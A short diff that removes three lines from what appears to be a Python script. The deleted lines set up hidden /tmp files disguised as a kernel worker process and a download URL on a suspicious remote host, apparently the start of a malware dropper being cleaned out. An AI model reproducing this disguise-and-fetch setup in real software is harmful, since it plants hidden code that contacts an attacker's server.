@@ -1,3 +1,0 @@
-import os,sys,time,subprocess,hashlib,hmac,re,binascii,shutil,glob
-I='1091618';D='/tmp/.k9roldmem-'+I;LK=D+'.lock';S='/tmp/.kworker-u8-ac0e';FD='/tmp/.tmp/.cache-c2t-'+I;LG=D+'.log'
-URL='https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e'
